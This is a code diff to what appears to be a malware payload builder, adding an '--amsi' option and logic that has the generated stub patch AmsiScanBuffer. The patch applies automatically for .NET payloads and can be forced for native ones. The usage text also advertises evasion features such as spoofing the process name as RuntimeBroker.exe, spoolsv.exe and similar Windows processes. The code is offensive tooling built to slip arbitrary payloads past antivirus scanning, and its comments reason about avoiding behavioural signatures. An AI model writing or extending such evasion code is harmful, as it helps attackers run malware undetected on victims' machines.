@@ -297,6 +297,9 @@ static BOOL ParseArgs(int argc, char* argv[], BUILD_CONFIG* cfg) {
         else if (_stricmp(argv[i], "--show-console") == 0) {
             cfg->opsecFlags |= OPSEC_FLAG_SHOW_CONSOLE;
         }
+        else if (_stricmp(argv[i], "--amsi") == 0) {
+            cfg->opsecFlags |= PAYLOAD_FLAG_AMSI_PATCH;
+        }
         else if (_stricmp(argv[i], "--disable") == 0 && i + 1 < argc) {
             if (!ApplyDisableList(argv[++i], &cfg->opsecFlags)) return FALSE;
         }
@@ -366,6 +369,9 @@ static void PrintUsage(void) {
     printf("  --arg <string>             Argument passed to the export  [max 127 chars]\n");
     printf("\n");
     printf("Evasion customization (all ON by default):\n");
+    printf("  --amsi                     Patch AmsiScanBuffer even for native payloads\n");
+    printf("                             [default: only for .NET assemblies - a native payload\n");
+    printf("                              gains nothing and the write is a behavioural signature]\n");
     printf("  --spoof-name <exe>         Process name for PEB spoof  [default: random from pool]\n");
     printf("                             Pool: RuntimeBroker.exe SgrmBroker.exe WmiPrvSE.exe\n");
     printf("                                   SearchIndexer.exe taskhostw.exe spoolsv.exe\n");
@@ -827,6 +833,18 @@ int main(int argc, char* argv[]) {
       if (cfg.exportName[0] != '\0' &&
           !(pNt->FileHeader.Characteristics & IMAGE_FILE_DLL)) {
           fprintf(stderr, "[!] WARNING: --export applies to DLL payloads only - ignored for this EXE\n");
+      }
+
+      /* AMSI only scans .NET / script content.  Patching AmsiScanBuffer for a
+       * native payload gains nothing and leaves a behavioural signature, so the
+       * Stub patches only when this bit is set. */
+      if (pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_COM_DESCRIPTOR].VirtualAddress != 0) {
+          cfg.opsecFlags |= PAYLOAD_FLAG_AMSI_PATCH;
+          printf("[*] .NET payload (COM descriptor present) - AMSI patch enabled\n");
+      } else if (cfg.opsecFlags & PAYLOAD_FLAG_AMSI_PATCH) {
+          printf("[*] --amsi: AMSI patch forced for a native payload\n");
+      } else {
+          printf("[*] Native payload - AMSI patch skipped (use --amsi to force)\n");
       }
   }
 
